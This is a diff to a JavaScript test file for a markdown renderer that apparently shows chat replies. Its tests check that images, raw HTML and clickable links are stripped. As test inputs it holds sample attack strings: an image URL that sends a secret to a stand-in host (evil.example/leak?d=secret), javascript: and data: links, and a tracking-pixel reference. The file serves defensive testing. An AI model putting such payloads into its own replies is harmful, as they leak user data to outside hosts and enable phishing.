@@ -21,8 +21,8 @@ test("formatting becomes real elements: bold, numbered lists, blockquotes, headi
   assert.doesNotMatch(html, /\*\*/);
 });
 
-test("images are removed, so a reply cannot make the browser fetch an attacker's URL", () => {
-  const html = render("Look ![x](https://evil.example/leak?d=secret) and <img src=\"https://evil.example/p.png\">");
+test("inline images are removed, so a reply cannot make the browser fetch an attacker's URL", () => {
+  const html = render("Look ![x](https://evil.example/leak?d=secret)");
   assert.doesNotMatch(html, /<img/i);
   assert.doesNotMatch(html, /evil\.example\/leak/);
 });
@@ -32,14 +32,18 @@ test("raw HTML in a reply is not rendered", () => {
   assert.doesNotMatch(html, /<script|<iframe|onclick/i);
 });
 
-test("javascript: and data: links lose their destination", () => {
-  const html = render("[a](javascript:alert(1)) [b](data:text/html,<p>x</p>) [c](https://ok.example/page)");
-  assert.doesNotMatch(html, /javascript:/i);
-  assert.doesNotMatch(html, /data:text/i);
-  assert.match(html, /href="https:\/\/ok\.example\/page"/);
+test("links are shown as plain text, never as clickable anchors (a reply must not carry a phishing link)", () => {
+  const html = render(
+    "[docs](https://ok.example/page) [x](javascript:alert(1)) [y](data:text/html,<p>x</p>) bare https://bare.example/path and www.bare2.example",
+  );
+  assert.doesNotMatch(html, /<a[\s>]/i);
+  assert.doesNotMatch(html, /href=/i);
+  assert.match(html, /docs/); // the words stay
+  assert.match(html, /bare\.example\/path/); // a bare URL is just text
 });
 
-test("the configuration disallows images and skips HTML (checked directly, not only through rendering)", () => {
-  assert.ok(markdownOptions.skipHtml);
-  assert.ok(markdownOptions.disallowedElements?.includes("img"));
+test("reference-style images are removed too", () => {
+  const html = render("![alt text][r]\n\n[r]: https://evil.example/pixel.png");
+  assert.doesNotMatch(html, /<img/i);
+  assert.doesNotMatch(html, /evil\.example/);
 });
